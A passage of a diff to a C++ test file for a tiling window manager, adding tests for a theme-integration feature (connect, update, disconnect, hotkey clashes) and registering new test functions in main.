+    CHECK(q.connect().empty() && q.connected() && !q.outdated());
+    CHECK(get(cfg / "imposter/index.tsx") == "imposter" && get(cfg / "imposter/LICENSE") == "gpl");
+    CHECK(get(cfg / "themes/imposter.tsx") == "theme" && get(cfg / "themes/workspace-dock.tsx").find("getWindowManager(\"hyprcider\")") != std::string::npos);
+    // nor does an update touch someone elses folder
+    fs::remove_all(cfg / "imposter"); put(cfg / "imposter/notes.txt", "mine");
+    CHECK(q.outdated() && !q.update().empty() && get(cfg / "imposter/notes.txt") == "mine");
+    fs::remove_all(cfg / "imposter");
+    CHECK(q.update().empty() && !q.outdated());
+    // an update leaves changed themes alone
+    put(cfg / "themes/imposter.tsx", "changed");
+    put(ours / "hyprcider/index.ts", "two"); fs::remove(ours / "hyprcider/old.ts");
+    CHECK(q.outdated() && q.update().empty() && !q.outdated());
+    CHECK(get(cfg / "hyprcider/index.ts") == "two" && !fs::exists(cfg / "hyprcider/old.ts") && get(cfg / "themes/imposter.tsx") == "changed");
+    put(ours / "imposter/index.tsx", "newer");
+    CHECK(q.outdated() && q.update().empty() && !q.outdated() && get(cfg / "imposter/index.tsx") == "newer");
+
+    CHECK(q.disconnect().empty() && !q.connected() && !fs::exists(cfg / "hyprcider") && !fs::exists(cfg / "imposter") && !fs::exists(cfg / "themes/waybar.tsx"));
+    CHECK(get(cfg / "themes/_imposter.tsx") == "changed" && get(cfg / "themes/workspace-dock.tsx") == dock && get(cfg / "themes/home.tsx") == "home");
+    CHECK(q.update().empty() && !q.connected()); // only when connected
+    CHECK(q.connect().empty() && get(cfg / "themes/imposter.tsx") == "changed" && !fs::exists(cfg / "themes/_imposter.tsx"));
+
+    // the theme picker on a key thats taken
+    const auto key = q.pickerHotkey();
+    CHECK(key && key->alt && !key->cmd && key->key == "p" && key->text == "alt+p");
+    Rig r("bind = SUPER, P, pseudo,\n");
+    SystemFacts f; f.quickzsh = cfg.string();
+    auto clashes = [&] { return std::ranges::count_if(problems(r.wm, f), [](auto& p) { return p.kind == Problem::Clash; }); };
+    CHECK(clashes() == 0);
+    handleHyprCtl(r.wm, "keyword hyprcider:super_key option", {});
+    CHECK(clashes() == 1);
+    put(cfg / "shell.tsx", "<Themes initial=\"home\" />");
+    CHECK(clashes() == 0 && !q.pickerHotkey());
+
+    HyprCtlExtras ex; ex.integrations = root.string(); ex.quickzshDir = cfg.string();
+    fs::rename(ours, root / "quickzsh");
+    CHECK(handleHyprCtl(r.wm, "quickzsh", ex) == "connected" && handleHyprCtl(r.wm, "quickzsh disconnect", ex) == "ok" && handleHyprCtl(r.wm, "quickzsh status", ex) == "not connected");
+    CHECK(handleHyprCtl(r.wm, "quickzsh connect", ex) == "ok" && handleHyprCtl(r.wm, "quickzsh what", ex) != "ok");
+    fs::remove_all(root);
+}
+
 static void testControlShortcuts() {
     using enum ControlKey;
     for (const char* k : {"c", "v", "x", "z", "a", "1", "comma", "minus"}) CHECK(controlShortcut(k, false, "com.apple.Safari") == Command);
@@ -2134,6 +2677,16 @@ int main(int argc, char** argv) {
     testFollowMouse();
     testResizeKeepsWorking();
     testNoHoles();
+    testReloadAndRetile();
+    testPause();
+    testDropPreview();
+    testSession();
+    testSessionDesktops();
+    testGestures();
+    testAppRules();
+    testPresetsAndImport();
+    testSearchAndPlan();
+    testDiagnostics();
     testDesktops();
     testDesktopsInAdvance();
     testStacks();
@@ -2143,6 +2696,10 @@ int main(int argc, char** argv) {
     if (argc > 1) testIPC(argv[1]); // path to hyprctl
     if (argc > 1) testLuaApi();
     testChangesWhileRunning();
+    testReserve();
+    testAttention();
+    testBarFacts();
+    testQuickzsh();
     testControlShortcuts();
     testOldName();
     testSetups();
